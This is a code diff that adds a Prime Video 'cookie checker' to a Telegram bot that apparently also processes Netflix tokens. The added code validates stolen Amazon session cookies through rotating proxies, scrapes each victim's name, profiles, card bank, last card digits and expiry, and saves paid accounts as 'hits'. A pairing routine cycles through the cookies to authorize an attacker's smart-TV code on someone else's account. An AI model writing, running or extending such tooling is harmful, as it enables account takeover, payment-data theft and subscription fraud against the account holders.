@@ -3018,10 +3018,547 @@ def main():
     input("\nPress Enter to exit...")
 
 # ======================================================================
+# PRIME VIDEO SOURCE (unchanged)
+# ======================================================================
+COOKIES_DIR = "Cookies"
+HITS_DIR = "/var/data/cookie folder/hits{primevideo}"
+PROXY_FILE = "{}"
+TIMEOUT = 30
+
+AMZ_CBL_URL = "https://www.amazon.com/a/code"
+
+PV_BROWSER_UA = ("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
+                 "(KHTML, like Gecko) Chrome/128.0.0.0 Safari/537.36")
+
+DEF_HDRS = {
+    "User-Agent": PV_BROWSER_UA,
+    "Accept-Language": "en-US,en;q=0.9",
+    "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+}
+
+REQUIRED_COOKIES = ("at-main", "at-main-av", "session-token")
+SESSION_KEYS = ("session-token", "sessionId", "session-id", "at-main", "at-main-av")
+
+TRANSLATE = {
+    "AF": "Afghanistan", "AX": "Aland Islands", "AL": "Albania", "DZ": "Algeria",
+    "AS": "American Samoa", "AD": "Andorra", "AO": "Angola", "AI": "Anguilla",
+    "AQ": "Antarctica", "AG": "Antigua and Barbuda", "AR": "Argentina", "AM": "Armenia",
+    "AW": "Aruba", "AU": "Australia", "AT": "Austria", "AZ": "Azerbaijan",
+    "BS": "Bahamas", "BH": "Bahrain", "BD": "Bangladesh", "BB": "Barbados",
+    "BY": "Belarus", "BE": "Belgium", "BZ": "Belize", "BJ": "Benin", "BM": "Bermuda",
+    "BT": "Bhutan", "BO": "Bolivia", "BQ": "Bonaire", "BA": "Bosnia and Herzegovina",
+    "BW": "Botswana", "BV": "Bouvet Island", "BR": "Brazil",
+    "IO": "British Indian Ocean Territory", "BN": "Brunei", "BG": "Bulgaria",
+    "BF": "Burkina Faso", "BI": "Burundi", "KH": "Cambodia", "CM": "Cameroon",
+    "CA": "Canada", "CV": "Cape Verde", "KY": "Cayman Islands",
+    "CF": "Central African Republic", "TD": "Chad", "CL": "Chile", "CN": "China",
+    "CX": "Christmas Island", "CC": "Cocos Islands", "CO": "Colombia", "KM": "Comoros",
+    "CG": "Congo", "CD": "DR Congo", "CK": "Cook Islands", "CR": "Costa Rica",
+    "CI": "Cote d'Ivoire", "HR": "Croatia", "CU": "Cuba", "CW": "Curacao",
+    "CY": "Cyprus", "CZ": "Czech Republic", "DK": "Denmark", "DJ": "Djibouti",
+    "DM": "Dominica", "DO": "Dominican Republic", "EC": "Ecuador", "EG": "Egypt",
+    "SV": "El Salvador", "GQ": "Equatorial Guinea", "ER": "Eritrea", "EE": "Estonia",
+    "ET": "Ethiopia", "FK": "Falkland Islands", "FO": "Faroe Islands", "FJ": "Fiji",
+    "FI": "Finland", "FR": "France", "GF": "French Guiana", "PF": "French Polynesia",
+    "TF": "French Southern Territories", "GA": "Gabon", "GM": "Gambia", "GE": "Georgia",
+    "DE": "Germany", "GH": "Ghana", "GI": "Gibraltar", "GR": "Greece",
+    "GL": "Greenland", "GD": "Grenada", "GP": "Guadeloupe", "GU": "Guam",
+    "GT": "Guatemala", "GG": "Guernsey", "GN": "Guinea", "GW": "Guinea-Bissau",
+    "GY": "Guyana", "HT": "Haiti", "HM": "Heard Island", "VA": "Vatican City",
+    "HN": "Honduras", "HK": "Hong Kong", "HU": "Hungary", "IS": "Iceland",
+    "IN": "India", "ID": "Indonesia", "IR": "Iran", "IQ": "Iraq", "IE": "Ireland",
+    "IM": "Isle of Man", "IL": "Israel", "IT": "Italy", "JM": "Jamaica", "JP": "Japan",
+    "JE": "Jersey", "JO": "Jordan", "KZ": "Kazakhstan", "KE": "Kenya", "KI": "Kiribati",
+    "KP": "North Korea", "KR": "South Korea", "KW": "Kuwait", "KG": "Kyrgyzstan",
+    "LA": "Laos", "LV": "Latvia", "LB": "Lebanon", "LS": "Lesotho", "LR": "Liberia",
+    "LY": "Libya", "LI": "Liechtenstein", "LT": "Lithuania", "LU": "Luxembourg",
+    "MO": "Macao", "MK": "North Macedonia", "MG": "Madagascar", "MW": "Malawi",
+    "MY": "Malaysia", "MV": "Maldives", "ML": "Mali", "MT": "Malta",
+    "MH": "Marshall Islands", "MQ": "Martinique", "MR": "Mauritania", "MU": "Mauritius",
+    "YT": "Mayotte", "MX": "Mexico", "FM": "Micronesia", "MD": "Moldova", "MC": "Monaco",
+    "MN": "Mongolia", "ME": "Montenegro", "MS": "Montserrat", "MA": "Morocco",
+    "MZ": "Mozambique", "MM": "Myanmar", "NA": "Namibia", "NR": "Nauru", "NP": "Nepal",
+    "NL": "Netherlands", "NC": "New Caledonia", "NZ": "New Zealand", "NI": "Nicaragua",
+    "NE": "Niger", "NG": "Nigeria", "NU": "Niue", "NF": "Norfolk Island",
+    "MP": "Northern Mariana Islands", "NO": "Norway", "OM": "Oman", "PK": "Pakistan",
+    "PW": "Palau", "PS": "Palestine", "PA": "Panama", "PG": "Papua New Guinea",
+    "PY": "Paraguay", "PE": "Peru", "PH": "Philippines", "PN": "Pitcairn", "PL": "Poland",
+    "PT": "Portugal", "PR": "Puerto Rico", "QA": "Qatar", "RE": "Reunion", "RO": "Romania",
+    "RU": "Russia", "RW": "Rwanda", "BL": "Saint Barthelemy", "SH": "Saint Helena",
+    "KN": "Saint Kitts and Nevis", "LC": "Saint Lucia", "MF": "Saint Martin",
+    "PM": "Saint Pierre and Miquelon", "VC": "Saint Vincent", "WS": "Samoa",
+    "SM": "San Marino", "ST": "Sao Tome and Principe", "SA": "Saudi Arabia",
+    "SN": "Senegal", "RS": "Serbia", "SC": "Seychelles", "SL": "Sierra Leone",
+    "SG": "Singapore", "SX": "Sint Maarten", "SK": "Slovakia", "SI": "Slovenia",
+    "SB": "Solomon Islands", "SO": "Somalia", "ZA": "South Africa",
+    "GS": "South Georgia", "SS": "South Sudan", "ES": "Spain", "LK": "Sri Lanka",
+    "SD": "Sudan", "SR": "Suriname", "SJ": "Svalbard", "SZ": "Eswatini",
+    "SE": "Sweden", "CH": "Switzerland", "SY": "Syria", "TW": "Taiwan",
+    "TJ": "Tajikistan", "TZ": "Tanzania", "TH": "Thailand", "TL": "Timor-Leste",
+    "TG": "Togo", "TK": "Tokelau", "TO": "Tonga", "TT": "Trinidad and Tobago",
+    "TN": "Tunisia", "TR": "Turkey", "TM": "Turkmenistan", "TC": "Turks and Caicos",
+    "TV": "Tuvalu", "UG": "Uganda", "UA": "Ukraine", "AE": "United Arab Emirates",
+    "GB": "United Kingdom", "US": "United States", "UM": "US Minor Outlying Islands",
+    "UY": "Uruguay", "UZ": "Uzbekistan", "VU": "Vanuatu", "VE": "Venezuela",
+    "VN": "Vietnam", "VG": "British Virgin Islands", "VI": "US Virgin Islands",
+    "WF": "Wallis and Futuna", "EH": "Western Sahara", "YE": "Yemen",
+    "ZM": "Zambia", "ZW": "Zimbabwe",
+}
+
+
+def parse_proxy_line(line):
+    line = line.strip()
+    if not line or line.startswith("#"):
+        return None
+    line = re.sub(r"^([a-zA-Z][a-zA-Z0-9+.-]*):/+", r"\1://", line)
+    line = re.sub(r"\s+", " ", line).strip()
+    m = re.match(
+        r"^(?P<scheme>https?|socks5h?|socks4a?)://"
+        r"(?:(?P<user>[^:@\s]+):(?P<password>[^@\s]+)@)?"
+        r"(?P<host>\[[^\]]+\]|[^:\s]+):(?P<port>\d+)$", line, re.IGNORECASE)
+    if m:
+        d = m.groupdict()
+        host = d["host"].strip().strip("[]")
+        url = f"{d['scheme']}://{d['user']}:{d['password']}@{host}:{d['port']}" if d.get("user") else f"{d['scheme']}://{host}:{d['port']}"
+        return {"http": url, "https": url}
+    m = re.match(r"^(?P<user>[^:@\s]+):(?P<password>[^@\s]+)@(?P<host>[^:\s]+):(?P<port>\d+)$", line)
+    if m:
+        d = m.groupdict()
+        return {"http": f"http://{d['user']}:{d['password']}@{d['host']}:{d['port']}", "https": f"http://{d['user']}:{d['password']}@{d['host']}:{d['port']}"}
+    m = re.match(r"^(?P<host>[^:\s]+):(?P<port>\d+)@(?P<user>[^:@\s]+):(?P<password>[^@\s]+)$", line)
+    if m:
+        d = m.groupdict()
+        return {"http": f"http://{d['user']}:{d['password']}@{d['host']}:{d['port']}", "https": f"http://{d['user']}:{d['password']}@{d['host']}:{d['port']}"}
+    m = re.match(r"^(?P<host>[^:\s]+):(?P<port>\d+)$", line)
+    if m:
+        d = m.groupdict()
+        return {"http": f"http://{d['host']}:{d['port']}", "https": f"http://{d['host']}:{d['port']}"}
+    parts = line.split(":")
+    if len(parts) == 4:
+        a, b, c, d = parts
+        if b.isdigit() and not d.isdigit():
+            return {"http": f"http://{c}:{d}@{a}:{b}", "https": f"http://{c}:{d}@{a}:{b}"}
+        if d.isdigit() and not b.isdigit():
+            return {"http": f"http://{a}:{b}@{c}:{d}", "https": f"http://{a}:{b}@{c}:{d}"}
+    for sep in (r"\s+", r"\|", r";", r","):
+        m = re.match(rf"^(?P<host>[^:\s]+):(?P<port>\d+){sep}(?P<user>[^:\s]+):(?P<password>\S+)$", line)
+        if m:
+            d = m.groupdict()
+            return {"http": f"http://{d['user']}:{d['password']}@{d['host']}:{d['port']}", "https": f"http://{d['user']}:{d['password']}@{d['host']}:{d['port']}"}
+    return None
+
+
+def load_proxies():
+    proxies = []
+    if os.path.exists(PROXY_FILE):
+        with open(PROXY_FILE, "r", encoding="utf-8") as f:
+            for line in f:
+                p = parse_proxy_line(line)
+                if p:
+                    proxies.append(p)
+    return proxies
+
+
+proxies_list = load_proxies()
+
+
+def normalize_to_netscape(raw_input):
+    if not raw_input:
+        return ""
+    s = raw_input.strip()
+    if s.startswith("[") and s.endswith("]"):
+        try:
+            arr = json.loads(s)
+            lines = ["# Netscape HTTP Cookie File"]
+            for c in arr:
+                dom = c.get("domain", ".amazon.com")
+                pfx = "#HttpOnly_" if c.get("httpOnly") and not c.get("domain", "").startswith("#HttpOnly_") else ""
+                lines.append(f"{pfx}{dom}\tTRUE\t{c.get('path','/')}\t{'TRUE' if c.get('secure') else 'FALSE'}\t{int(c.get('expirationDate',0))}\t{c.get('name','')}\t{c.get('value','')}")
+            return "\n".join(lines)
+        except Exception:
+            pass
+    if "=" in s and "\t" not in s:
+        return "# Netscape HTTP Cookie File\n" + "\n".join(
+            f".amazon.com\tTRUE\t/\tFALSE\t0\t{p.split('=',1)[0].strip()}\t{p.split('=',1)[1].strip()}"
+            for p in s.split(";") if "=" in p
+        )
+    ck_lines = ["# Netscape HTTP Cookie File"]
+    for line in s.splitlines():
+        line = line.strip()
+        if not line or (line.startswith("#") and not line.startswith("#HttpOnly_")):
+            continue
+        p = line.split("\t")
+        if len(p) >= 7 and p[5].strip():
+            ck_lines.append(line)
+    return "\n".join(ck_lines) if len(ck_lines) > 1 else s
+
+
+def parse_netscape_cookies(raw_cookie_text):
+    ck = {}
+    for line in (raw_cookie_text or "").splitlines():
+        line = line.strip()
+        if not line or (line.startswith("#") and not line.startswith("#HttpOnly_")):
+            continue
+        p = line.split("\t")
+        if len(p) >= 7 and p[5].strip():
+            ck[p[5].strip()] = "\t".join(p[6:]).strip().strip('"')
+    return ck
+
+
+def build_amazon_cookie_header(cookies_dict):
+    pairs = []
+    for k, v in cookies_dict.items():
+        ak = re.sub(r"-main-av$", "-main", k)
+        pairs.extend([f"{ak}={v}"] + ([f"{k}={v}"] if ak != k else []))
+    return "; ".join(pairs)
+
+
+def build_prime_cookie_header(cookies_dict):
+    return "; ".join(f"{k}={v}" for k, v in cookies_dict.items())
+
+
+def load_cookie_file(path):
+    raw = open(path, "r", encoding="utf-8", errors="ignore").read()
+    normalized = normalize_to_netscape(raw)
+    jar = parse_netscape_cookies(normalized)
+    return jar, normalized
+
+
+def has_session(jar):
+    return any(k in jar for k in SESSION_KEYS)
+
+
+def sanitize(name):
+    return re.sub(r"[^\w\-. ]", "_", name).strip() or "unknown"
+
+
+def list_cookie_files():
+    if not os.path.isdir(COOKIES_DIR):
+        return []
+    return sorted(
+        os.path.join(COOKIES_DIR, f)
+        for f in os.listdir(COOKIES_DIR)
+        if f.lower().endswith((".txt", ".cookie", ".json"))
+    )
+
+
+def validate_session(cookies_dict, proxy=None):
+    if not any(k in cookies_dict for k in ("at-main", "at-main-av", "session-token")):
+        return {"valid": False, "expired": True, "error": "Missing essential authentication cookies"}
+
+    last_err = None
+    for attempt in range(2):
+        try:
+            r = requests.get(
+                AMZ_CBL_URL,
+                headers={**DEF_HDRS, "Cookie": build_amazon_cookie_header(cookies_dict)},
+                proxies=proxy,
+                allow_redirects=False,
+                timeout=TIMEOUT,
+                verify=False,
+            )
+            if r.status_code == 200 and ("cbl-input-code-form" in r.text or "cbl-registration-field" in r.text):
+                return {"valid": True, "expired": False}
+            if r.status_code in (301, 302, 307) and "signin" in r.headers.get("Location", ""):
+                return {"valid": False, "expired": True, "error": "Session expired or logged out"}
+            return {"valid": False, "expired": False, "error": f"Unexpected HTTP status {r.status_code}"}
+        except Exception as ex:
+            last_err = str(ex)
+            if attempt == 0:
+                time.sleep(1)
+                continue
+            return {"valid": False, "expired": False, "error": last_err}
+
+    return {"valid": False, "expired": False, "error": last_err or "unknown"}
+
+
+def fetch_subscription_details(cookies_dict, proxy=None):
+    lc = cookies_dict.get("lc-main-av") or cookies_dict.get("lc-main") or "en_US"
+    info = {
+        "valid": False,
+        "plan": "Prime Video",
+        "country": lc.split("_")[-1].upper() if "_" in lc else "US",
+        "account_name": None,
+        "payment_method": None,
+        "card_bank": None,
+        "subscription_id": None,
+        "profiles": None,
+        "ubid": cookies_dict.get("ubid-main-av") or cookies_dict.get("ubid-main") or "Unknown",
+        "is_subscribed": False,
+    }
+    try:
+        r = requests.get(
+            "https://www.primevideo.com/settings/your-account",
+            headers={**DEF_HDRS, "Cookie": build_prime_cookie_header(cookies_dict)},
+            proxies=proxy,
+            allow_redirects=False,
+            timeout=TIMEOUT,
+            verify=False,
+        )
+        if r.status_code in (301, 302, 303, 307, 308) and "/region/" in r.headers.get("Location", ""):
+            loc = r.headers.get("Location", "")
+            r = requests.get(
+                loc if loc.startswith("http") else f"https://www.primevideo.com{loc}",
+                headers={**DEF_HDRS, "Cookie": build_prime_cookie_header(cookies_dict)},
+                proxies=proxy,
+                allow_redirects=False,
+                timeout=TIMEOUT,
+                verify=False,
+            )
+        if r.status_code == 200:
+            t = r.text
+            info["valid"] = True
+            c_m = re.search(r'"recordTerritory":\s*"([^"]+)"', t)
+            plan_m = re.search(r'"header":\s*\{\s*"title":\s*\{[^}]*"string":\s*"([^"]+)"', t)
+            sub_m = re.search(r'subscriptionId=([A-Z0-9]+)', t)
+            bank_m = re.search(r'"name":\s*\{\s*"dvString":\s*\{\s*"attrs":\s*\{\},\s*"string":\s*"([^"]+)"', t)
+            if c_m:
+                info["country"] = c_m.group(1).upper()
+            if bank_m:
+                info["card_bank"] = bank_m.group(1)
+            if sub_m:
+                info["subscription_id"] = sub_m.group(1)
+            info["plan"] = plan_m.group(1) if plan_m else ("Amazon Prime" if "Amazon Prime" in t else "Prime Video")
+            card_m = re.search(r'"paymentMethodNumber":\s*\{\s*"prefix":\s*"([^"]*)",\s*"lastDigits":\s*"([^"]*)"\s*\}', t)
+            hdr_m = re.search(r'"paymentMethodHeader":\s*"([^"]+)"', t)
+            exp_m = re.search(r'"paymentMethodExpirationDate":\s*\{\s*"year":\s*(\d+),\s*"month":\s*(\d+)\s*\}', t)
+            if card_m:
+                info["payment_method"] = f"{hdr_m.group(1) if hdr_m else 'Card'} - {card_m.group(2)}"
+                if exp_m:
+                    info["payment_method"] += f" (Exp: {exp_m.group(2)}/{exp_m.group(1)})"
+            else:
+                sc = re.search(r'(?:se terminant par|ending in|terminada en)\s*(\d+)', t, re.I)
+                if sc:
+                    info["payment_method"] = f"Card - {sc.group(1)}"
+            profs = re.findall(r'"profileName":\s*"([^"]+)"', t) + re.findall(r'data-testid="pv-nav-change-profile-[^"]*"\s+aria-label="([^"]+)"', t)
+            if profs:
+                info["profiles"] = ", ".join(dict.fromkeys(profs))
+            nm = re.search(r'"customerName":\s*"([^"]+)"', t) or re.search(r'(?:Bienvenido|Bienvenue|Hello|Hola|Hallo|Welcome)[,\s]+([A-Za-z0-9\s]{2,30})', t)
+            if nm:
+                info["account_name"] = nm.group(1).strip()
+            info["is_subscribed"] = bool(info["subscription_id"] or info["payment_method"])
+        else:
+            info["valid"] = True
+    except Exception:
+        pass
+    return info
+
+
+def check(cookie_path):
+    jar, raw = load_cookie_file(cookie_path)
+    name = os.path.basename(cookie_path)
+
+    if not has_session(jar):
+        return {"file": name, "status": "BAD", "user": "-", "country": "-", "paid": "-", "raw": raw}
+
+    proxy = random.choice(proxies_list) if proxies_list else None
+    chk = validate_session(jar, proxy)
+
+    if not chk["valid"]:
+        return {"file": name, "status": "BAD", "user": "-", "country": "-", "paid": "-", "raw": raw,
+                "error": chk.get("error")}
+
+    det = fetch_subscription_details(jar, proxy)
+    user = det.get("account_name") or "unknown"
+    country = det.get("country", "XX")
+    paid = "YES" if det.get("is_subscribed") else "NO"
+    status = "HIT" if paid == "YES" else "FREE"
+
+    return {"file": name, "status": status, "user": user, "country": country, "paid": paid,
+            "plan": det.get("plan", "-"), "raw": raw}
+
+
+def pair_smart_tv(cookies_dict, tv_code, proxy=None):
+    code = re.sub(r"[^A-Za-z0-9]", "", tv_code or "").upper().strip()
+    if len(code) != 6:
+        return {"success": False, "error": "Invalid TV code format"}
+
+    s = requests.Session()
+    ck_hdr = build_amazon_cookie_header(cookies_dict)
+    hdrs = {**DEF_HDRS, "Cookie": ck_hdr}
+
+    try:
+        r = s.get(AMZ_CBL_URL, headers=hdrs, proxies=proxy, allow_redirects=False,
+                  timeout=TIMEOUT, verify=False)
+    except Exception as ex:
+        return {"success": False, "error": f"Failed to reach Amazon CBL: {ex}"}
+
+    if r.status_code in (301, 302) and "signin" in r.headers.get("Location", ""):
+        return {"success": False, "error": "Session expired"}
+    if r.status_code != 200:
+        return {"success": False, "error": f"HTTP {r.status_code}"}
+
+    csrf_m = re.search(r"name=['\"]csrfToken['\"][^>]*value=['\"]([^'\"]+)['\"]", r.text, re.I)
+    if not csrf_m:
+        return {"success": False, "error": "CSRF token not found"}
+
+    lang_m = re.search(r"name=['\"]language['\"][^>]*value=['\"]([^'\"]+)['\"]", r.text, re.I)
+
+    for k, v in s.cookies.get_dict().items():
+        ck_hdr += f"; {k}={v}"
+
+    post_hdrs = {
+        **hdrs,
+        "Cookie": ck_hdr,
+        "Content-Type": "application/x-www-form-urlencoded",
+        "Origin": "https://www.amazon.com",
+        "Referer": AMZ_CBL_URL,
+    }
+
+    try:
+        pr = s.post(
+            AMZ_CBL_URL,
+            data={
+                "csrfToken": csrf_m.group(1),
+                "cbl-code": code,
+                "language": lang_m.group(1) if lang_m else "en_US",
+            },
+            headers=post_hdrs,
+            proxies=proxy,
+            allow_redirects=False,
+            timeout=TIMEOUT,
+            verify=False,
+        )
+    except Exception as ex:
+        return {"success": False, "error": f"POST failed: {ex}"}
+
+    loc = pr.headers.get("Location", "")
+    st = parse_qs(urlparse(loc).query).get("cbl-status", [""])[0]
+
+    if any(k in loc or k in st for k in ("success", "successfully_authorized")):
+        return {"success": True, "device": "Smart TV"}
+
+    if "/a/code/info" in loc:
+        try:
+            ir = s.get(loc if loc.startswith("http") else f"https://www.amazon.com{loc}",
+                       headers=hdrs, proxies=proxy, timeout=TIMEOUT, verify=False)
+            dev_m = re.search(r'<div class="a-column a-span9 a-span-last">\s*([^<]+)\s*</div>',
+                              ir.text, re.I)
+            app_csrf = (re.search(r'name=[\'"]csrfToken[\'"]\s+value=[\'"]([^\'"]+)[\'"]',
+                                  ir.text, re.I) or csrf_m).group(1)
+            ar = s.post(
+                "https://www.amazon.com/a/code/info/approve",
+                data={"cbl-code": code, "csrfToken": app_csrf},
+                headers={**post_hdrs, "Referer": loc},
+                proxies=proxy,
+                allow_redirects=False,
+                timeout=TIMEOUT,
+                verify=False,
+            )
+            aloc = ar.headers.get("Location", "")
+            ast = parse_qs(urlparse(aloc).query).get("cbl-status", [""])[0]
+            if any(k in aloc or k in ast for k in ("success", "successfully_authorized")) or ar.status_code == 200:
+                return {"success": True, "device": dev_m.group(1).strip() if dev_m else "Smart TV"}
+            return {"success": False, "error": f"Rejected: {ast or aloc}"}
+        except Exception as ex:
+            return {"success": False, "error": f"Approve failed: {ex}"}
+
+    if "invalid_code" in st or "invalid_code" in loc:
+        return {"success": False, "error": "Invalid or expired TV code"}
+
+    if "/ap/signin" in loc:
+        return {"success": False, "error": "Session expired"}
+
+    if pr.status_code == 200 and any(k in pr.text for k in ("success", "Connected")):
+        return {"success": True, "device": "Smart TV"}
+
+    return {"success": False, "error": "Authorization unsuccessful"}
+
+
+def flow_check():
+    files = list_cookie_files()
+    if not files:
+        print("[!] no cookies found. drop .txt cookie files into 'Cookies/'.")
+        return
+
+    os.makedirs(HITS_DIR, exist_ok=True)
+    hits = 0
+    print(f"[*] checking {len(files)} cookie(s) one by one...\n")
+
+    for path in files:
+        res = check(path)
+        print(f"[{res['status']}] {res['file']} | {res['user']} | {res['country']} | paid={res['paid']}")
+
+        if res["status"] == "HIT":
+            hits += 1
+            out = os.path.join(HITS_DIR, f"{sanitize(res['user'])}-{sanitize(res['country'])}-PAID.txt")
+            with open(out, "w", encoding="utf-8") as fh:
+                fh.write(res.get("raw", ""))
+
+    print(f"\n[*] done. {hits} hit(s) saved to '{HITS_DIR}/'")
+
+
+def flow_tv_login():
+    files = list_cookie_files()
+    if not files:
+        print("[!] no cookies found. drop .txt cookie files into 'Cookies/'.")
+        return
+
+    code = input("\nEnter the TV activation code: ").strip()
+    if not code:
+        print("[!] empty code, nothing to do.")
+        return
+
+    cleaned = re.sub(r"[^A-Za-z0-9]", "", code)
+    if len(cleaned) != 6:
+        print("[!] code must be exactly 6 alphanumeric characters.")
+        return
+    code = cleaned.upper()
+
+    if proxies_list:
+        print(f"[*] {len(proxies_list)} proxy(ies) loaded.")
+    print(f"[*] {len(files)} cookie(s) loaded. trying random ones until one lands...\n")
+
+    pool = files[:]
+    random.shuffle(pool)
+
+    for i, path in enumerate(pool, 1):
+        print(f"[{i}/{len(pool)}] trying -> {os.path.basename(path)}")
+
+        jar, raw = load_cookie_file(path)
+        if not has_session(jar):
+            print(f"  [BAD]  no session cookie")
+            continue
+
+        proxy = random.choice(proxies_list) if proxies_list else None
+
+        chk = validate_session(jar, proxy)
+        if not chk["valid"]:
+            print(f"  [BAD]  session dead: {chk.get('error', '')}")
+            continue
+
+        det = fetch_subscription_details(jar, proxy)
+        result = pair_smart_tv(jar, code, proxy)
+
+        if result["success"]:
+            print(f"  [HIT]  TV ACTIVATED with: {os.path.basename(path)}")
+            print(f"  [*]    device: {result.get('device', 'Smart TV')}")
+            print(f"  [*]    country: {det.get('country', 'Unknown')}")
+            print(f"  [*]    plan: {det.get('plan', 'Prime Video')}")
+            if det.get("profiles"):
+                print(f"  [*]    profiles: {det.get('profiles')}")
+            print(f"\n[+] TV ACTIVATED with: {os.path.basename(path)}")
+            return
+
+        err = result.get("error", "unknown")
+        print(f"  [FAIL] {err}")
+
+        err_lower = err.lower()
+        if "invalid or expired tv code" in err_lower:
+            print("\n[-] The code is invalid or expired. Try a fresh code from your TV.")
+            return
+        if "already_authorized" in err_lower:
+            print("\n[-] This code was already authorized on another device.")
+            return
+
+        time.sleep(0.5)
+
+    print("\n[-] NONE of the cookies activated this code.")
+    print("    -> code may be expired, or already used, or all cookies dead.")
+
+
+# ======================================================================
 # TELEGRAM BOT LAYER
-# The whole original checker above is used unmodified.
-# Everything below only wraps it: takes .txt/.json/.zip, unpacks archives,
-# checks one by one with a live CPM animation, stores hits, serves a UI.
 # ======================================================================
 import hashlib
 import io
@@ -3040,23 +3577,25 @@ BOT_TOKEN = (os.environ.get("BOT_TOKEN") or "").strip()
 ALLOWED_CHATS = {
     c.strip() for c in (os.environ.get("ALLOWED_CHAT_IDS") or "").replace(";", ",").split(",") if c.strip()
 }
+ADMIN_CHATS = {
+    c.strip() for c in (os.environ.get("ADMIN_CHAT_IDS") or "").replace(";", ",").split(",") if c.strip()
+}
 
 DATA_DIR = (os.environ.get("DATA_DIR") or "/var/data").strip() or "/var/data"
 os.makedirs(DATA_DIR, exist_ok=True)
 os.chdir(DATA_DIR)
 
-INBOX_DIR = "inbox"
+for _sub in ("work", "done", "accounts", "hits", "Cookies", "Results"):
+    os.makedirs(_sub, exist_ok=True)
+
 WORK_DIR = "work"
 DONE_DIR = "done"
 ACC_DIR = "accounts"
 SEEN_DB = "seen_netflixids.txt"
+SEEN_PV_DB = "seen_prime.txt"
 SEEN_EMAILS_DB = "seen_emails.txt"
 
-for _d in (INBOX_DIR, WORK_DIR, DONE_DIR, ACC_DIR):
-    os.makedirs(_d, exist_ok=True)
-
-MAX_INDIVIDUAL = int(os.environ.get("MAX_INDIVIDUAL", "0") or 0)
-ANIM_INTERVAL = float(os.environ.get("ANIM_INTERVAL", "4") or 4)
+ANIM_INTERVAL = float(os.environ.get("ANIM_INTERVAL", "3") or 3)
 NOTIFY_PLANS = (os.environ.get("NOTIFY_PLANS") or "premium,standard,standard_with_ads,basic,mobile")
 ALLOWED_FOLDERS = [
     "Premium",
@@ -3074,13 +3613,22 @@ STATE = {"running": 0, "threads": 0}
 THREAD_OVERRIDE = {}
 UI_STATE = {}
 CURRENT_CHAT = [None]
+CURRENT_JOB = [None]
+
+SVC_NF = "nf"
+SVC_PV = "pv"
+SVC_NAME = {SVC_NF: "Netflix", SVC_PV: "Prime Video"}
 
 NF_PHONE = "https://www.netflix.com/unsupported?nftoken={}"
 NF_TV = "https://www.netflix.com/tv8?nftoken={}"
 NF_PC = "https://www.netflix.com/login?nftoken={}"
 
+SPIN = ["⠋", "⠙", "⠹", "⠸", "⠼", "⠴", "⠦", "⠧", "⠇", "⠏"]
+PULSE = ["▰▱▱▱▱▱▱▱▱▱", "▰▰▱▱▱▱▱▱▱▱", "▰▰▰▱▱▱▱▱▱▱", "▰▰▰▰▱▱▱▱▱▱", "▰▰▰▰▰▱▱▱▱▱",
+         "▰▰▰▰▰▰▱▱▱▱", "▰▰▰▰▰▰▰▱▱▱", "▰▰▰▰▰▰▰▰▱▱", "▰▰▰▰▰▰▰▰▰▱", "▰▰▰▰▰▰▰▰▰▰"]
+
 COMMANDS = [
-    ("start", "Welcome panel"),
+    ("start", "Services panel"),
     ("accounts", "Browse stored accounts"),
     ("stats", "Live job and store stats"),
     ("threads", "Set concurrency"),
@@ -3091,8 +3639,24 @@ COMMANDS = [
 ]
 
 
+PROXY_FILE = "proxy.txt"
+proxies_list = load_proxies()
+
+
 def log(msg):
     print(f"[bot] {msg}", flush=True)
+
+
+def refresh_proxies():
+    global proxies_list
+    proxies_list = load_proxies()
+    return proxies_list
+
+
+def is_admin(chat_id):
+    if not ADMIN_CHATS:
+        return True
+    return str(chat_id) in ADMIN_CHATS
 
 
 def resolve_threads(chat_id=None):
@@ -3113,8 +3677,7 @@ def tg(method, timeout=70, **params):
         return {}
     url = f"https://api.telegram.org/bot{BOT_TOKEN}/{method}"
     try:
-        r = requests.post(url, data=params, timeout=timeout)
-        return r.json()
+        return requests.post(url, data=params, timeout=timeout).json()
     except Exception as exc:
         log(f"tg {method} failed: {exc}")
         return {}
@@ -3122,17 +3685,13 @@ def tg(method, timeout=70, **params):
 
 def send_message(chat_id, text, reply_markup=None):
     text = text or ""
-    for chunk_start in range(0, max(len(text), 1), 4000):
-        chunk = text[chunk_start:chunk_start + 4000]
+    for start in range(0, max(len(text), 1), 4000):
+        chunk = text[start:start + 4000]
         if not chunk:
             continue
-        params = {
-            "chat_id": chat_id,
-            "text": chunk,
-            "parse_mode": "HTML",
-            "disable_web_page_preview": "true",
-        }
-        if reply_markup and chunk_start == 0:
+        params = {"chat_id": chat_id, "text": chunk, "parse_mode": "HTML",
+                  "disable_web_page_preview": "true"}
+        if reply_markup and start == 0:
             params["reply_markup"] = json.dumps(reply_markup)
         tg("sendMessage", **params)
 
@@ -3143,8 +3702,8 @@ def send_document(chat_id, path, caption=""):
             requests.post(
                 f"https://api.telegram.org/bot{BOT_TOKEN}/sendDocument",
                 data={"chat_id": chat_id, "caption": caption[:1000]},
-                files={"document": (os.path.basename(path), fh, "text/plain")},
-                timeout=300,
+                files={"document": (os.path.basename(path), fh, "application/zip")},
+                timeout=600,
             )
     except Exception as exc:
         log(f"sendDocument failed: {exc}")
@@ -3163,13 +3722,8 @@ def send_bytes(chat_id, filename, payload, caption=""):
 
 
 def edit_card(chat_id, message_id, text, keyboard=None):
-    payload = {
-        "chat_id": chat_id,
-        "message_id": message_id,
-        "text": text,
-        "parse_mode": "HTML",
-        "disable_web_page_preview": "true",
-    }
+    payload = {"chat_id": chat_id, "message_id": message_id, "text": text,
+               "parse_mode": "HTML", "disable_web_page_preview": "true"}
     if keyboard:
         payload["reply_markup"] = json.dumps(keyboard)
     tg("editMessageText", **payload)
@@ -3180,52 +3734,59 @@ def answer_cb(cb_id, text=""):
 
 
 def is_authorized(chat_id):
-    if not ALLOWED_CHATS:
-        return True
-    return str(chat_id) in ALLOWED_CHATS
+    return (not ALLOWED_CHATS) or str(chat_id) in ALLOWED_CHATS
 
 
-def load_seen():
-    if not os.path.exists(SEEN_DB):
+def read_seen(path):
+    if not os.path.exists(path):
         return set()
     try:
-        with open(SEEN_DB, "r", encoding="utf-8") as f:
-            return {line.strip() for line in f if line.strip()}
+        with open(path, "r", encoding="utf-8") as f:
+            return {l.strip() for l in f if l.strip()}
     except Exception:
         return set()
 
 
-def append_seen(values):
+def append_seen(path, values):
     if not values:
         return
-    with open(SEEN_DB, "a", encoding="utf-8") as f:
-        for value in values:
-            f.write(value + "\n")
+    with open(path, "a", encoding="utf-8") as f:
+        for v in values:
